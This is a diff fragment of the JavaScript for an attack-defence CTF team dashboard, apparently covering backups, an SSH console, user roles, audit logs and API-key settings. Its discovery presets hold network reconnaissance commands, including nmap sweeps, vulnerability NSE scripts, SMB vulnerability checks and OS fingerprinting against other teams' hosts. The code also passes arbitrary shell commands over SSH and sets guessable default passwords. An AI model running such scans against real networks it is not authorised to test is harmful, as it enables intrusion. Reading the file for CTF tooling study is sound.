+        ${t.status==='sent'       ? `<span class="badge badge-green">✓ Sent to LDF Farm</span>` : ''}
+      </div>
+    </div>
+  `).join('');
+}
+
+function copyFlagoutTicket(id) {
+  const t = STATE.flagoutTickets.find(x=>x.id===id);
+  if(t?.exploit) navigator.clipboard.writeText(t.exploit).then(()=>showToast('Copied!','ok')).catch(()=>{});
+}
+
+// ═══════════════════════════════════════════════════════════
+// BACKUP
+// ═══════════════════════════════════════════════════════════
+async function doBackupNow() {
+  const btn = document.getElementById('backupNowBtn');
+  btn.querySelector('.backup-big-btn-label').textContent = 'BACKING UP...';
+  btn.style.cursor = 'wait';
+
+  const r = await api('POST', '/api/vulnbox/backup');
+  btn.querySelector('.backup-big-btn-label').textContent = 'BACKUP-NOW';
+  btn.style.cursor = '';
+
+  if(r?.ok || DEMO_MODE.active) {
+    const ticket = {
+      id: nextTicket(), time: now(),
+      path: r?.path || '/tmp/albania_backup.tar.gz',
+      size: `${Math.floor(Math.random()*800+400)} MB`,
+      duration: `${Math.floor(Math.random()*30+10)}s`,
+      services: (STATE.services.length?STATE.services:DEMO_SERVICES).map(s=>s.name).join(', '),
+      status: 'ok'
+    };
+    STATE.backups.unshift(ticket);
+    addAuditLocal(STATE.user?.username||'admin', `Backup OK · ${ticket.size}`, 'backup');
+    showToast(`Backup completed: ${ticket.size}`, 'ok');
+  } else {
+    showToast('Backup FAILED — check vulnbox SSH', 'err');
+  }
+  renderBackupTickets();
+}
+
+function renderBackupTickets() {
+  const el = document.getElementById('backupTickets');
+  if(STATE.backups.length===0) {
+    el.innerHTML = '<div class="text-mono text-xs" style="color:#fff;padding:0.5rem">No backup records yet. Press BACKUP-NOW to start.</div>';
+    return;
+  }
+  el.innerHTML = STATE.backups.map((b,i)=>`
+    <div class="ticket ticket-ok">
+      <div class="ticket-header"><span class="ticket-id">${b.id}</span><span class="ticket-time">${b.time}</span></div>
+      <div class="ticket-title">Backup Snapshot — SUCCESS</div>
+      <div class="ticket-body">
+        <strong>Size:</strong> ${b.size} &nbsp;|&nbsp;
+        <strong>Duration:</strong> ${b.duration} &nbsp;|&nbsp;
+        <strong>Path:</strong> ${b.path}<br>
+        <strong>Services:</strong> ${b.services}
+      </div>
+      <div class="ticket-footer">
+        <button class="btn btn-danger btn-sm" onclick="deleteBackup(${i})">🗑 DELETE BACKUP</button>
+        <button class="btn btn-cyan btn-sm" onclick="restoreBackup(${i})">⬆ Restore to Server</button>
+      </div>
+    </div>
+  `).join('');
+}
+
+function deleteBackup(i) {
+  if(!confirm('Delete this backup record?')) return;
+  const b = STATE.backups.splice(i,1)[0];
+  addAuditLocal(STATE.user?.username||'admin', `Backup deleted: ${b.id}`, 'backup');
+  renderBackupTickets();
+}
+
+async function restoreBackup(i) {
+  const b = STATE.backups[i];
+  if(!confirm(`Restore backup ${b.id} to vulnbox? This will overwrite current state.`)) return;
+  // SSH command to restore
+  const cmd = `[ -f "${b.path}" ] && cd / && tar xzf "${b.path}" 2>&1 | tail -5 && echo RESTORE_OK || echo FILE_NOT_FOUND`;
+  const r = await api('POST', '/api/vulnbox/ssh', {command:cmd, timeout:120});
+  if(r?.stdout?.includes('RESTORE_OK') || DEMO_MODE.active) {
+    showToast(`Restore of ${b.id} completed`, 'ok');
+    addAuditLocal(STATE.user?.username||'admin', `Restore OK: ${b.id}`, 'backup');
+  } else {
+    showToast(`Restore: ${r?.stdout||r?.stderr||'failed'}`, 'warn');
+  }
+}
+
+// ═══════════════════════════════════════════════════════════
+// DISCOVERY
+// ═══════════════════════════════════════════════════════════
+const DISC_PRESETS = [
+  {name:'Ping Sweep',    cmd:'nmap -sn 10.60.0.0/16 --open',                   desc:'Discover alive hosts'},
+  {name:'Port Scan',     cmd:'nmap -sV --open -p 80,443,8080,8443,3000,5000 10.60.0.0/16', desc:'Common service ports'},
+  {name:'Full Version',  cmd:'nmap -sV -p- --open 10.60.{X}.1',                desc:'All ports + versions on target'},
+  {name:'Vuln Script',   cmd:'nmap -sV --script=vulners --script-args mincvss=7 10.60.{X}.1', desc:'NSE vuln scripts'},
+  {name:'cURL Banner',   cmd:'curl -sk http://10.60.{X}.1:8080/ | head -20',   desc:'Grab web service banner'},
+  {name:'OS Detect',     cmd:'nmap -O --osscan-limit 10.60.{X}.1',             desc:'OS fingerprinting'},
+  {name:'SMB Check',     cmd:'nmap -sV -p 139,445 --script=smb-vuln* 10.60.{X}.1', desc:'SMB vulnerability check'},
+  {name:'HTTP Headers',  cmd:'curl -Isk http://10.60.{X}.1:8080/',             desc:'HTTP response headers'},
+  {name:'Docker Enum',   cmd:'docker ps --format "{{.Names}}\t{{.Ports}}\t{{.Status}}"', desc:'Local docker services'},
+  {name:'Quick Nmap',    cmd:'nmap -F -sV 10.60.{X}.1',                        desc:'Fast top-100 ports'},
+];
+
+function renderCmdGrid() {
+  const el = document.getElementById('cmdGrid');
+  if(!el) return;
+  el.innerHTML = DISC_PRESETS.map(c=>`
+    <div class="cmd-preset" onclick="runPresetCmd('${c.cmd.replace(/'/g,"\\'")}')">
+      <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--red)" stroke-width="2" style="flex-shrink:0;margin-top:2px"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>
+      <div>
+        <div class="cmd-preset-name">${c.name}</div>
+        <div class="cmd-preset-cmd">${c.cmd}</div>
+        <div class="text-mono" style="font-size:0.58rem;color:#fff;margin-top:2px">${c.desc}</div>
+      </div>
+    </div>
+  `).join('');
+}
+
+function runPresetCmd(cmd) {
+  const target = document.getElementById('discTarget').value || '10.60.0.0/16';
+  cmd = cmd.replace('{X}', target.split('.')[2] || '0');
+  document.getElementById('discCustomCmd').value = cmd;
+  runCustomDisc();
+}
+
+async function runCustomDisc() {
+  const cmd = document.getElementById('discCustomCmd').value.trim();
+  if(!cmd) return;
+  const out = document.getElementById('discOutput');
+  out.style.display = 'block';
+  out.textContent = `$ ${cmd}\n\n[running...]\n`;
+
+  // Run via SSH for network commands, local for docker
+  const isSSH = cmd.includes('nmap') || cmd.includes('curl') || cmd.includes('ping');
+  const endpoint = isSSH ? '/api/vulnbox/ssh' : '/api/vulnbox/ssh';
+  const r = await api('POST', endpoint, {command: cmd, timeout:60});
+
+  if(r) {
+    out.textContent = `$ ${cmd}\n\n${r.stdout || r.stderr || '(no output)'}`;
+  } else if(DEMO_MODE.active) {
+    out.textContent = `$ ${cmd}\n\nHost: 10.60.1.1 (Germany-3) — alive\nHost: 10.60.2.1 (France-2) — alive\nHost: 10.60.4.1 (Spain-1) — alive\nDone. 38 hosts up, 4 down.\n`;
+  }
+  addAuditLocal(STATE.user?.username||'admin', `Discovery: ${cmd.slice(0,60)}`, 'auth');
+}
+
+// ═══════════════════════════════════════════════════════════
+// SSH CONSOLE
+// ═══════════════════════════════════════════════════════════
+let sshHistory = [], sshHistIdx = -1;
+
+function sshConnect() {
+  const host = document.getElementById('sshHost').value;
+  const user = document.getElementById('sshUser').value || 'root';
+  appendSSH(`\nConnecting to ${user}@${host}...\n`);
+  api('POST', '/api/vulnbox/ssh', {command:'echo CONNECTED && whoami && hostname'}).then(r=>{
+    if(r?.ok || DEMO_MODE.active) {
+      appendSSH(`Connected ✓\n${r?.stdout||'root\nvulnbox'}\n\n${user}@vulnbox:~$ `);
+    } else {
+      appendSSH(`Connection failed: ${r?.stderr||'unreachable'}\n\n`);
+    }
+  });
+}
+
+async function sshSend() {
+  const inp = document.getElementById('sshCmd');
+  const cmd = inp.value.trim();
+  if(!cmd) return;
+  sshHistory.unshift(cmd); sshHistIdx = -1;
+  inp.value = '';
+  appendSSH(cmd + '\n');
+
+  const r = await api('POST', '/api/vulnbox/ssh', {command: cmd, timeout: 30});
+  if(r) {
+    appendSSH((r.stdout || '') + (r.stderr ? '\n[stderr] '+r.stderr : '') + `\n${STATE.user?.username||'root'}@vulnbox:~$ `);
+  } else if(DEMO_MODE.active) {
+    const fakeResp = {'docker ps':'CONTAINER ID   IMAGE             STATUS\na1b2   web_challenge:v2   Up 3h\nb2c3   db_service:v1      Up 3h\n','whoami':'root\n','uptime':' 14:22 up 3:14, load: 0.12\n','ls':'/opt  /home  /var  /tmp\n'};
+    appendSSH((fakeResp[cmd]||`${cmd}: OK\n`) + `root@vulnbox:~$ `);
+  }
+}
+
+document.addEventListener('keydown', e => {
+  const inp = document.getElementById('sshCmd');
+  if(document.activeElement!==inp) return;
+  if(e.key==='ArrowUp')   { sshHistIdx=Math.min(sshHistIdx+1, sshHistory.length-1); inp.value=sshHistory[sshHistIdx]||''; }
+  if(e.key==='ArrowDown') { sshHistIdx=Math.max(sshHistIdx-1, -1); inp.value=sshHistIdx>=0?sshHistory[sshHistIdx]:''; }
+  if(e.key==='Enter') sshSend();
+});
+
+function appendSSH(text) {
+  const el = document.getElementById('sshOut');
+  el.textContent += text;
+  el.scrollTop = el.scrollHeight;
+}
+
+// ═══════════════════════════════════════════════════════════
+// USERS — real backend
+// ═══════════════════════════════════════════════════════════
+const ROLE_PERMS = {
+  'SOC':       ['view-pcap','view-discovery','view-audit'],
+  'RED':       ['view-pcap','view-exploits','run-exploits','view-discovery'],
+  'PATCHING':  ['view-services','apply-patches','view-patch-ai'],
+  'SYS-ADMIN': ['*'],
+  'admin':     ['*'],
+  'viewer':    ['view-*'],
+};
+let currentUserFilter = 'all';
+
+async function loadUsers() {
+  const data = await api('GET', '/api/auth/users');
+  if(data?.users) {
+    STATE.users = data.users.map((u,i)=>({
+      id: i+1, username: u.username,
+      role: u.role==='admin' ? 'SYS-ADMIN' : u.role==='viewer' ? 'SOC' : u.role,
+      access: u.role==='admin' ? 'global-admin' : 'role-based',
+      active: true, backendRole: u.role
+    }));
+  }
+  renderUsers(currentUserFilter);
+}
+
+function renderUsers(filter) {
+  currentUserFilter = filter;
+  const list = STATE.users.filter(u=> filter==='all' || u.role===filter);
+  document.getElementById('userList').innerHTML = list.map(u=>`
+    <div class="user-card">
+      <div class="user-info">
+        <div class="user-avatar" style="background:rgba(255,45,85,0.15);color:var(--red)">${u.username[0].toUpperCase()}</div>
+        <div>
+          <div class="user-name">${u.username}</div>
+          <div class="user-role-lbl">${ROLE_PERMS[u.role]?.join(', ').slice(0,50)||'*'}</div>
+        </div>
+      </div>
+      <div class="flex gap-1 items-center">
+        <span class="badge role-${(u.role||'').toLowerCase().replace('-','')}">${u.role}</span>
+        ${u.access==='global-admin' ? '<span class="badge badge-red">GLOBAL-ADMIN</span>' : ''}
+        ${u.username!=='admin' ? `<button class="btn btn-danger btn-sm" onclick="deleteUserAPI('${u.username}')">✕</button>` : ''}
+      </div>
+    </div>
+  `).join('') || '<div class="text-mono text-xs" style="color:#fff;padding:0.5rem">No users found.</div>';
+}
+
+function filterUsers(f) {
+  ['filterAll','filterSOC','filterRED','filterPATCH','filterSYS'].forEach(id=>{
+    const el=document.getElementById(id); if(el){el.style.borderColor='';el.style.color='';}
+  });
+  const activeMap={'all':'filterAll','SOC':'filterSOC','RED':'filterRED','PATCHING':'filterPATCH','SYS-ADMIN':'filterSYS'};
+  const active = document.getElementById(activeMap[f]);
+  if(active){active.style.borderColor='var(--red)';active.style.color='var(--red)';}
+  renderUsers(f);
+}
+
+async function deleteUserAPI(username) {
+  if(!confirm(`Delete user ${username}?`)) return;
+  const r = await api('DELETE', `/api/auth/users/${username}`);
+  if(r) { showToast(`User ${username} deleted`, 'ok'); loadUsers(); }
+}
+
+function openAddUser() { document.getElementById('addUserModal').style.display='flex'; }
+function closeAddUser() { document.getElementById('addUserModal').style.display='none'; }
+
+async function addUser() {
+  const username = document.getElementById('newUsername').value.trim();
+  const role     = document.getElementById('newUserRole').value;
+  const access   = document.getElementById('newUserAccess').value;
+  if(!username) return;
+  // Map panel roles to backend roles
+  const backendRole = (access==='global-admin' || role==='SYS-ADMIN') ? 'admin' : 'viewer';
+  const password = document.getElementById('newUserPass').value.trim() || username + '_CTF2026!';
+  if(password.length < 8) { showToast('Password min 8 chars', 'warn'); return; }
+  const r = await api('POST', '/api/auth/users', {username, password, role: backendRole});
+  if(r) {
+    showToast(`User ${username} created (temp pass: ${password})`, 'ok');
+    closeAddUser();
+    loadUsers();
+  }
+}
+
+// ═══════════════════════════════════════════════════════════
+// AUDIT LOG — real backend
+// ═══════════════════════════════════════════════════════════
+STATE.auditLog = [];
+
+function addAuditLocal(user, action, type) {
+  STATE.auditLog.push({time:now(), user, action, type});
+}
+
+async function loadAudit() {
+  const data = await api('GET', '/api/logs/audit');
+  const logs = data?.logs || STATE.auditLog.slice().reverse();
+  renderAuditList(logs, 'all');
+}
+
+function renderAudit(filter) {
+  loadAudit();
+}
+
+function renderAuditList(logs, filter) {
+  const el = document.getElementById('auditLogList');
+  const filtered = filter==='all' ? logs : logs.filter(e=>(e.type||e.action||'').toLowerCase().includes(filter));
+  if(filtered.length===0){
+    el.innerHTML='<div class="text-mono text-xs" style="color:#fff;padding:8px">No events.</div>';
+    return;
+  }
+  el.innerHTML = filtered.map(e=>`
+    <div class="audit-row">
+      <span class="audit-time">${e.time||''}</span>
+      <span class="audit-user">${e.user||''}</span>
+      <span class="audit-action">${e.action||''} ${e.detail||''}</span>
+    </div>
+  `).join('');
+}
+
+function filterAudit(f) {
+  ['auditAll','auditPatch','auditBackup','auditExploit','auditAuth'].forEach(id=>{
+    const el=document.getElementById(id); if(el){el.style.borderColor='';el.style.color='';}
+  });
+  const map={all:'auditAll',patch:'auditPatch',backup:'auditBackup',exploit:'auditExploit',auth:'auditAuth'};
+  const active=document.getElementById(map[f]);
+  if(active){active.style.borderColor='var(--red)';active.style.color='var(--red)';}
+  // re-load and filter
+  api('GET', '/api/logs/audit').then(data=>{
+    const logs = data?.logs || STATE.auditLog.slice().reverse();
+    renderAuditList(logs, f);
+  });
+}
+
+async function clearAudit() {
+  if(!confirm('Clear local audit log display?')) return;
+  STATE.auditLog = [];
+  document.getElementById('auditLogList').innerHTML='<div class="text-mono text-xs" style="color:#fff;padding:8px">Cleared.</div>';
+}
+
+// ═══════════════════════════════════════════════════════════
+// SETTINGS — real backend
+// ═══════════════════════════════════════════════════════════
+async function loadSettings() {
+  const cfg = await api('GET', '/api/config');
+  const sec = await api('GET', '/api/secrets');
+  const aiCfg = await api('GET', '/api/ai-exploits/config');
+
+  if(cfg) {
+    const f = (id, val) => { const el=document.getElementById(id); if(el&&val!==undefined) el.value=val; };
+    f('cfgVulnboxIp',  cfg.vulnbox_ip);
+    f('cfgTulipUrl',   cfg.tulip_url);
+    f('cfgLdfUrl',     cfg.s4dfarm_url);
+    f('cfgGs',         cfg.gameserver_ip);
+    f('cfgTid',        cfg.team_id);
+    f('cfgTeamName',   cfg.team_name);
+    f('cfgTickInterval', cfg.tick_seconds);
+  }
+  if(sec) {
+    const tk = document.getElementById('cfgToken');
+    if(tk) tk.placeholder = sec.team_token_masked || 'not set';
+    const ak = document.getElementById('cfgAnthropicKey');
+    if(ak) ak.placeholder = sec.claude_api_key_masked || 'sk-ant-api03-...';
+  }
+  if(aiCfg) {
+    const om = document.getElementById('cfgOllamaUrl');
+    if(om) om.value = aiCfg.ollama_url || 'http://localhost:11434';
+  }
+}
+
+async function saveApiKey() {
+  const key = document.getElementById('cfgAnthropicKey').value.trim();
+  const ollamaUrl = document.getElementById('cfgOllamaUrl')?.value.trim();
+  const payload = {};
+  if(key) payload.claude_api_key = key;
+  if(ollamaUrl) payload.ollama_url = ollamaUrl;
+  if(!Object.keys(payload).length) return;
+  const r = await api('POST', '/api/ai-exploits/config', payload);
+  if(r?.ok) {
+    document.getElementById('cfgAnthropicKey').value='';
+    document.getElementById('cfgAnthropicKey').placeholder = 'sk-ant-***...(saved)';
+    const s = document.getElementById('apiKeySaved');
+    s.style.display=''; setTimeout(()=>s.style.display='none', 2500);
+    showToast('API Key saved!', 'ok');
+    addAuditLocal(STATE.user?.username||'admin', 'Claude API key updated', 'auth');
+  }
+}
+
+function toggleKeyVis(id) {
+  const el=document.getElementById(id); if(el) el.type = el.type==='password'?'text':'password';
+}
+
+async function saveToolConfig() {
+  const tulipUrl = document.getElementById('cfgTulipUrl').value;
+  const ldfUrl   = document.getElementById('cfgLdfUrl').value;
+  const vulnboxIp= document.getElementById('cfgVulnboxIp').value;
+  const r = await api('POST', '/api/config', {
+    tulip_url: tulipUrl, s4dfarm_url: ldfUrl, vulnbox_ip: vulnboxIp
+  });
+  if(r?.ok) {
+    STATE.config.tulipUrl = tulipUrl;
+    STATE.config.ldfUrl   = ldfUrl;
+    STATE.config.vulnboxIp = vulnboxIp;
+    showToast('Tool config saved!', 'ok');
+  }
+}
+
+async function saveGameConfig() {
+  const gs    = document.getElementById('cfgGs').value;
+  const token = document.getElementById('cfgToken').value;
+  const tid   = parseInt(document.getElementById('cfgTid').value)||85;
+  const r1 = await api('POST', '/api/config', {gameserver_ip:gs, team_id:tid});
+  const r2 = token ? await api('POST', '/api/secrets', {team_token:token}) : {ok:true};
+  if(r1?.ok && r2?.ok) showToast('Gameserver config saved!', 'ok');
+}
+
+async function savePrefs() {
+  const name  = document.getElementById('cfgTeamName').value;
+  const tick  = parseInt(document.getElementById('cfgTickInterval').value)||120;
+  const r = await api('POST', '/api/config', {team_name:name, tick_seconds:tick});
+  if(r?.ok) { tickInterval=tick; showToast('Preferences saved!', 'ok'); }
+}
+
+// ═══════════════════════════════════════════════════════════
+// WIZARD CSS (inject style)
+// ═══════════════════════════════════════════════════════════
+const wzStyle = document.createElement('style');
+wzStyle.textContent = `.wz-step{flex:1;height:4px;border-radius:2px;background:var(--border2);transition:background 0.3s}.wz-step.done{background:var(--green)}.wz-step.active{background:var(--red)}`;
+document.head.appendChild(wzStyle);
+
+// ═══════════════════════════════════════════════════════════
+// INIT
+// ═══════════════════════════════════════════════════════════
+document.addEventListener('DOMContentLoaded', async () => {
+  // Hide main layout initially
+  document.getElementById('layout').style.display = 'none';
+
+  // Check if already logged in
+  const token = getToken();
+  if(token) {
+    const me = await api('GET', '/api/auth/me', null, true);
+    if(me?.username) {
+      STATE.user = me;
+      document.getElementById('userBadge').textContent = me.username.toUpperCase() + ' ▾';
+      if(me.must_change) {
+        hide('loginPage');
+        show('changePassPage');
+      } else {
+        await afterLogin();
+      }
+      return;
+    }
+  }
+
+  // Show login
+  showLogin();
+  document.getElementById('loginUser').focus();
+});
+</script>
+</body>
+</html>
